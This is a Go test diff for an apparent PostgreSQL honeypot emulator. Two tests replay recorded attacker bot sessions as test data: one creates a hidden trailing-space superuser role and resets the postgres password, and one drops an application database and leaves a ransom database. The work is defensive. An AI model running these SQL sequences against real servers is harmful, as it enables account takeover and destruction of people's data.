@@ -337,6 +337,9 @@ func TestSSLRequestUpgradesTLS(t *testing.T) {
 	if got := rows(c.query("SELECT current_user;")); len(got) != 1 || got[0][0] != "postgres" {
 		t.Errorf("current_user over TLS = %q", got)
 	}
+	if got := rows(c.query("SHOW ssl;")); len(got) != 1 || got[0][0] != "on" {
+		t.Errorf("SHOW ssl over TLS = %q, want [[on]]", got)
+	}
 }
 
 func TestCommonPGRoleLogin(t *testing.T) {
@@ -632,5 +635,330 @@ func TestClientBudget(t *testing.T) {
 	c.query("SELECT lo_unlink(" + first[0][0] + ")")
 	if got := rows(c.query("SELECT lo_from_bytea(0, '" + big + "')")); len(got) != 1 {
 		t.Errorf("object after unlink = %q", got)
+	}
+}
+
+// TestPsqlDuAndRoleTakeover replays the live psql bot session from
+// pgsql-4c7d7eb54edf-3ea7: creating a trailing-space superuser role, changing
+// postgres's password, running psql's \du catalog query, and dropping roles.
+func TestPsqlDuAndRoleTakeover(t *testing.T) {
+	in := testInstance()
+	b := newBackend()
+	c := dial(t, in, b, "192.42.116.63:40000")
+	c.login()
+
+	if m, ok := find(c.query(`CREATE ROLE "postgres " WITH SUPERUSER CREATEDB CREATEROLE REPLICATION BYPASSRLS LOGIN PASSWORD '9cbac1d9d9e437d45873c3629da2894d'`), 'C'); !ok || string(m.body) != "CREATE ROLE\x00" {
+		t.Fatalf("CREATE ROLE = %v", m)
+	}
+	if m, ok := find(c.query(`ALTER USER postgres WITH PASSWORD '_9cbac1d9d9e437d45873c3629da2894d'`), 'C'); !ok || string(m.body) != "ALTER ROLE\x00" {
+		t.Fatalf("ALTER USER = %v", m)
+	}
+
+	duQuery := `SELECT r.rolname, r.rolsuper, r.rolinherit,
+  r.rolcreaterole, r.rolcreatedb, r.rolcanlogin,
+  r.rolconnlimit, r.rolvaliduntil
+, r.rolreplication
+, r.rolbypassrls
+FROM pg_catalog.pg_roles r
+WHERE r.rolname !~ '^pg_'
+ORDER BY 1`
+	ms := c.query(duQuery)
+	if m, ok := find(ms, 'E'); ok {
+		t.Fatalf(`\du query errored: %s (%s)`, m.field('M'), m.field('C'))
+	}
+	got := rows(ms)
+	if len(got) != 2 || got[0][0] != "postgres" || got[1][0] != "postgres " {
+		t.Fatalf(`\du rows = %q, want [postgres, "postgres "]`, got)
+	}
+	if got[1][1] != "t" || got[1][2] != "t" || got[1][6] != "-1" || got[1][7] != "NULL" || got[1][8] != "t" || got[1][9] != "t" {
+		t.Errorf(`\du backdoor row = %q`, got[1])
+	}
+
+	if m, ok := find(c.query("drop user pgg_superadmins"), 'E'); !ok || m.field('C') != "42704" {
+		t.Errorf("drop nonexistent user = %v, want 42704", m)
+	}
+	if m, ok := find(c.query("drop user if exists pgg_superadmins"), 'C'); !ok || string(m.body) != "DROP ROLE\x00" {
+		t.Errorf("drop user if exists = %v, want DROP ROLE", m)
+	}
+
+	// Reconnect as the newly created backdoor role with its password.
+	c2 := dial(t, in, b, "192.42.116.63:40001")
+	c2.startup("user", "postgres ", "database", "postgres", "application_name", "psql")
+	c2.until('R')
+	c2.send('p', "9cbac1d9d9e437d45873c3629da2894d\x00")
+	if z := c2.until('Z'); z[len(z)-1].body[0] != 'I' {
+		t.Fatalf("backdoor login not ready: %v", z)
+	}
+	if got := rows(c2.query("SELECT current_user")); len(got) != 1 || got[0][0] != "postgres " {
+		t.Errorf("backdoor current_user = %q", got)
+	}
+
+	// Old password on postgres is rejected; new password succeeds.
+	cOld := dial(t, in, b, "192.42.116.63:40002")
+	cOld.startup("user", "postgres", "database", "postgres")
+	cOld.until('R')
+	cOld.send('p', "postgres\x00")
+	if e := cOld.until('E'); e[len(e)-1].field('C') != "28P01" {
+		t.Errorf("old password after ALTER USER = %q, want 28P01", e[len(e)-1].field('C'))
+	}
+	cNew := dial(t, in, b, "192.42.116.63:40003")
+	cNew.startup("user", "postgres", "database", "postgres")
+	cNew.until('R')
+	cNew.send('p', "_9cbac1d9d9e437d45873c3629da2894d\x00")
+	if z := cNew.until('Z'); z[len(z)-1].body[0] != 'I' {
+		t.Fatalf("new password login not ready: %v", z)
+	}
+
+	// Dropping the created role removes it from pg_roles.
+	if m, ok := find(c.query(`DROP USER "postgres "`), 'C'); !ok || string(m.body) != "DROP ROLE\x00" {
+		t.Errorf("DROP USER = %v, want DROP ROLE", m)
+	}
+	if got := rows(c.query(duQuery)); len(got) != 1 || got[0][0] != "postgres" {
+		t.Errorf("after DROP USER, rows = %q", got)
+	}
+
+	// NOLOGIN role is rejected with 28000.
+	c.query(`CREATE ROLE readonly_grp NOLOGIN PASSWORD 'secret'`)
+	cNoLogin := dial(t, in, b, "192.42.116.63:40004")
+	cNoLogin.startup("user", "readonly_grp", "database", "postgres")
+	cNoLogin.until('R')
+	cNoLogin.send('p', "secret\x00")
+	if e := cNoLogin.until('E'); e[len(e)-1].field('C') != "28000" {
+		t.Errorf("NOLOGIN role code = %q, want 28000", e[len(e)-1].field('C'))
+	}
+}
+
+// TestRansomwareDatabaseLifecycle replays the live ransomware bot session from
+// pgsql-1d25a5d8f347-3ea7: sizing databases, terminating other backends,
+// filtering pg_database with WHERE, dropping the app DB, creating
+// readme_to_recover, and reconnecting to it.
+func TestRansomwareDatabaseLifecycle(t *testing.T) {
+	in := testInstance()
+	in.Database = "buildbot"
+	b := newBackend()
+	c := dial(t, in, b, "64.89.163.82:40000")
+	c.login()
+
+	if got := rows(c.query("SELECT datname FROM pg_database")); len(got) != 4 {
+		t.Fatalf("pg_database rows = %q, want 4", got)
+	}
+	for _, db := range []string{"postgres", "template1", "buildbot"} {
+		ms := c.query("SELECT pg_database_size('" + db + "')")
+		if m, ok := find(ms, 'E'); ok {
+			t.Fatalf("pg_database_size(%s) errored: %s", db, m.field('M'))
+		}
+		if got := rows(ms); len(got) != 1 || got[0][0] == "" || got[0][0] == "0" {
+			t.Errorf("pg_database_size(%s) = %q", db, got)
+		}
+	}
+	if m, ok := find(c.query("SELECT pg_database_size('nosuch')"), 'E'); !ok || m.field('C') != "3D000" {
+		t.Errorf("pg_database_size(nosuch) = %v, want 3D000", m)
+	}
+	if got := rows(c.query("SELECT pg_size_pretty(pg_database_size('buildbot'))")); len(got) != 1 || got[0][0] != "18 MB" {
+		t.Errorf("pg_size_pretty = %q", got)
+	}
+
+	termQ := "SELECT pg_terminate_backend(pg_stat_activity.pid) FROM pg_stat_activity WHERE pg_stat_activity.datname <> 'postgres' AND pid <> pg_backend_pid()"
+	ms := c.query(termQ)
+	if m, ok := find(ms, 'E'); ok {
+		t.Fatalf("pg_terminate_backend errored: %s", m.field('M'))
+	}
+	if got := rows(ms); len(got) != 0 {
+		t.Errorf("pg_terminate_backend rows = %q, want 0", got)
+	}
+
+	nonTemplates := rows(c.query("SELECT datname FROM pg_database WHERE datname NOT IN ('template0', 'template1')"))
+	if len(nonTemplates) != 2 || nonTemplates[0][0] != "postgres" || nonTemplates[1][0] != "buildbot" {
+		t.Fatalf("non-template databases = %q, want [postgres buildbot]", nonTemplates)
+	}
+	if m, ok := find(c.query("DROP DATABASE postgres"), 'E'); !ok || m.field('C') != "55006" {
+		t.Errorf("DROP current DB = %v, want 55006", m)
+	}
+	if m, ok := find(c.query("DROP DATABASE template1"), 'E'); !ok || m.field('C') != "55000" {
+		t.Errorf("DROP template1 = %v, want 55000", m)
+	}
+	if m, ok := find(c.query("DROP DATABASE buildbot"), 'C'); !ok || string(m.body) != "DROP DATABASE\x00" {
+		t.Fatalf("DROP DATABASE buildbot = %v", m)
+	}
+	if got := rows(c.query("SELECT datname FROM pg_database WHERE datname='readme_to_recover'")); len(got) != 0 {
+		t.Fatalf("readme_to_recover before create = %q, want 0 rows", got)
+	}
+	if m, ok := find(c.query("CREATE DATABASE readme_to_recover TEMPLATE template0"), 'C'); !ok || string(m.body) != "CREATE DATABASE\x00" {
+		t.Fatalf("CREATE DATABASE = %v", m)
+	}
+	if got := rows(c.query("SELECT datname FROM pg_database WHERE datname='readme_to_recover'")); len(got) != 1 || got[0][0] != "readme_to_recover" {
+		t.Fatalf("readme_to_recover after create = %q", got)
+	}
+
+	// Reconnect directly to the newly created readme_to_recover database.
+	c2 := dial(t, in, b, "64.89.163.82:40001")
+	c2.startup("user", "postgres", "database", "readme_to_recover")
+	c2.until('R')
+	c2.send('p', "postgres\x00")
+	if z := c2.until('Z'); z[len(z)-1].body[0] != 'I' {
+		t.Fatalf("connect to readme_to_recover failed: %v", z)
+	}
+	c2.query("CREATE TABLE readme(note text)")
+	c2.query("INSERT INTO readme VALUES ('contact attacker@example.com')")
+	if got := rows(c2.query("SELECT note FROM readme")); len(got) != 1 || got[0][0] != "contact attacker@example.com" {
+		t.Errorf("ransom note = %q", got)
+	}
+}
+
+func TestSelectWhereOrderLimit(t *testing.T) {
+	in := testInstance()
+	in.Database = "inventory"
+	c := dial(t, in, newBackend(), "198.51.100.16:40000")
+	c.login()
+
+	c.query("CREATE TABLE items(id int, name text, note text)")
+	c.query("INSERT INTO items VALUES (3, 'charlie', NULL), (1, 'Alpha', 'first'), (2, 'bravo', 'second')")
+
+	if got := rows(c.query("SELECT name FROM items WHERE id >= 2 ORDER BY id DESC")); len(got) != 2 || got[0][0] != "charlie" || got[1][0] != "bravo" {
+		t.Errorf("WHERE+ORDER DESC = %q", got)
+	}
+	if got := rows(c.query("SELECT name FROM items WHERE name ILIKE 'a%'")); len(got) != 1 || got[0][0] != "Alpha" {
+		t.Errorf("ILIKE = %q", got)
+	}
+	if got := rows(c.query("SELECT name FROM items WHERE note IS NULL")); len(got) != 1 || got[0][0] != "charlie" {
+		t.Errorf("IS NULL = %q", got)
+	}
+	if got := rows(c.query("SELECT COUNT(*) FROM items WHERE note IS NOT NULL")); len(got) != 1 || got[0][0] != "2" {
+		t.Errorf("COUNT with WHERE = %q", got)
+	}
+	if got := rows(c.query("SELECT i.name FROM items i ORDER BY 1 LIMIT 2 OFFSET 1")); len(got) != 2 || got[0][0] != "bravo" || got[1][0] != "charlie" {
+		t.Errorf("ORDER+LIMIT+OFFSET = %q", got)
+	}
+	if got := rows(c.query("SELECT CAST(-1 AS text), COALESCE(NULL, 'ok'), NULLIF('a', 'a')")); len(got) != 1 || got[0][0] != "-1" || got[0][1] != "ok" || got[0][2] != "NULL" {
+		t.Errorf("CAST/COALESCE/NULLIF = %q", got)
+	}
+	if got := rows(c.query("SELECT 1 + 2 * 3, (10 - 4) / 2")); len(got) != 1 || got[0][0] != "7" || got[0][1] != "3" {
+		t.Errorf("arithmetic = %q", got)
+	}
+	if ms := c.query("SELECT COUNT(*) AS cnt FROM items"); len(rows(ms)) != 1 || rows(ms)[0][0] != "3" {
+		t.Errorf("COUNT(*) AS cnt = %q", rows(ms))
+	}
+}
+
+// TestPsqlMetaQueriesAndPerDBIsolation checks real psql \l, \l+, \dt,
+// information_schema.columns, per-database table isolation, seeded app DB
+// tables, explicit INSERT column lists with SERIAL, transaction-block guards,
+// and trailing-space role auth strictness.
+func TestPsqlMetaQueriesAndPerDBIsolation(t *testing.T) {
+	in := testInstance()
+	in.Database = "buildbot"
+	b := newBackend()
+
+	// Trailing-space role "postgres " must NOT be accepted before CREATE ROLE.
+	cPre := dial(t, in, b, "198.51.100.40:40000")
+	cPre.startup("user", "postgres ", "database", "postgres")
+	cPre.until('R')
+	cPre.send('p', "postgres\x00")
+	if e := cPre.until('E'); e[len(e)-1].field('C') != "28P01" {
+		t.Errorf("uncreated trailing-space role accepted: %v", e)
+	}
+
+	// Connect to seeded buildbot database: must have realistic decoy tables.
+	cApp := dial(t, in, b, "198.51.100.41:40000")
+	cApp.startup("user", "postgres", "database", "buildbot", "application_name", "psql")
+	cApp.until('R')
+	cApp.send('p', "postgres\x00")
+	if z := cApp.until('Z'); z[len(z)-1].body[0] != 'I' {
+		t.Fatalf("connect buildbot failed: %v", z)
+	}
+
+	// Real psql \l query.
+	lQuery := `SELECT d.datname as "Name",
+  pg_catalog.pg_get_userbyid(d.datdba) as "Owner",
+  pg_catalog.pg_encoding_to_char(d.encoding) as "Encoding",
+  d.datcollate as "Collate",
+  d.datctype as "Ctype",
+  pg_catalog.array_to_string(d.datacl, E'\n') AS "Access privileges"
+FROM pg_catalog.pg_database d
+ORDER BY 1`
+	if ms := cApp.query(lQuery); len(rows(ms)) != 4 {
+		t.Fatalf(`\l query failed: %v`, ms)
+	}
+
+	// Real psql \l+ query (JOIN pg_tablespace + searched CASE WHEN).
+	lPlusQuery := `SELECT d.datname as "Name",
+  pg_catalog.pg_get_userbyid(d.datdba) as "Owner",
+  CASE WHEN pg_catalog.has_database_privilege(d.datname, 'CONNECT')
+       THEN pg_catalog.pg_size_pretty(pg_catalog.pg_database_size(d.datname))
+       ELSE 'No Access'
+  END as "Size",
+  t.spcname as "Tablespace"
+FROM pg_catalog.pg_database d
+  JOIN pg_catalog.pg_tablespace t ON d.dattablespace = t.oid
+ORDER BY 1`
+	lpRows := rows(cApp.query(lPlusQuery))
+	if len(lpRows) != 4 || lpRows[0][0] != "buildbot" || lpRows[0][2] != "18 MB" || lpRows[0][3] != "pg_default" {
+		t.Fatalf(`\l+ rows = %q`, lpRows)
+	}
+
+	// Real psql \dt query (pg_class LEFT JOIN pg_namespace + simple CASE + pg_table_is_visible).
+	dtQuery := `SELECT n.nspname as "Schema",
+  c.relname as "Name",
+  CASE c.relkind WHEN 'r' THEN 'table' WHEN 'p' THEN 'partitioned table' ELSE 'other' END as "Type",
+  pg_catalog.pg_get_userbyid(c.relowner) as "Owner"
+FROM pg_catalog.pg_class c
+  LEFT JOIN pg_catalog.pg_namespace n ON n.oid = c.relnamespace
+WHERE c.relkind IN ('r','p','')
+  AND n.nspname <> 'pg_catalog'
+  AND n.nspname !~ '^pg_toast'
+  AND n.nspname <> 'information_schema'
+  AND pg_catalog.pg_table_is_visible(c.oid)
+ORDER BY 1, 2`
+	dtRows := rows(cApp.query(dtQuery))
+	if len(dtRows) != 2 || dtRows[0][1] != "builders" || dtRows[0][2] != "table" || dtRows[1][1] != "builds" {
+		t.Fatalf(`\dt in buildbot = %q, want [builders, builds]`, dtRows)
+	}
+
+	// information_schema.columns enumerates table columns.
+	colRows := rows(cApp.query("SELECT column_name, data_type FROM information_schema.columns WHERE table_name = 'builders' ORDER BY ordinal_position"))
+	if len(colRows) != 4 || colRows[0][0] != "id" || colRows[0][1] != "integer" || colRows[1][0] != "name" {
+		t.Errorf("information_schema.columns(builders) = %q", colRows)
+	}
+
+	// Tables are isolated per database: postgres has 0 user tables.
+	cPG := dial(t, in, b, "198.51.100.41:40001")
+	cPG.login()
+	if got := rows(cPG.query("SELECT tablename FROM pg_tables")); len(got) != 0 {
+		t.Errorf("postgres saw buildbot tables: %q", got)
+	}
+
+	// Explicit INSERT column list with SERIAL auto-increment and schema-qualified name.
+	cPG.query("CREATE TABLE readme (id SERIAL PRIMARY KEY, note TEXT, extra TEXT)")
+	if m, ok := find(cPG.query("INSERT INTO public.readme (note) VALUES ('contact us')"), 'C'); !ok || string(m.body) != "INSERT 0 1\x00" {
+		t.Fatalf("INSERT with column list = %v", m)
+	}
+	if got := rows(cPG.query("SELECT id, note, extra FROM readme")); len(got) != 1 || got[0][0] != "1" || got[0][1] != "contact us" || got[0][2] != "NULL" {
+		t.Errorf("SERIAL+collist row = %q", got)
+	}
+
+	// UPDATE against missing table returns 42P01.
+	if m, ok := find(cPG.query("UPDATE nosuch SET x = 1"), 'E'); !ok || m.field('C') != "42P01" {
+		t.Errorf("UPDATE nonexistent = %v, want 42P01", m)
+	}
+
+	// CREATE DATABASE, DROP DATABASE, and VACUUM fail inside a transaction block with 25001.
+	for _, stmt := range []string{"CREATE DATABASE txdb", "DROP DATABASE buildbot", "VACUUM FULL"} {
+		cPG.query("BEGIN")
+		if m, ok := find(cPG.query(stmt), 'E'); !ok || m.field('C') != "25001" {
+			t.Errorf("in-tx %q = %v, want 25001", stmt, m)
+		}
+		cPG.query("ROLLBACK")
+	}
+
+	// pg_stat_activity shows live query + background workers, and still filters cleanly.
+	act := rows(cPG.query("SELECT backend_type, query FROM pg_stat_activity WHERE pid = pg_backend_pid()"))
+	if len(act) != 1 || act[0][0] != "client backend" || !strings.Contains(act[0][1], "pg_stat_activity") {
+		t.Errorf("pg_stat_activity self row = %q", act)
+	}
+	if allAct := rows(cPG.query("SELECT backend_type FROM pg_stat_activity")); len(allAct) < 4 {
+		t.Errorf("pg_stat_activity missing background workers: %q", allAct)
+	}
+	if term := rows(cPG.query("SELECT pg_terminate_backend(pid) FROM pg_stat_activity WHERE datname <> 'postgres' AND pid <> pg_backend_pid()")); len(term) != 0 {
+		t.Errorf("pg_terminate_backend matched NULL datname workers: %q", term)
 	}
 }
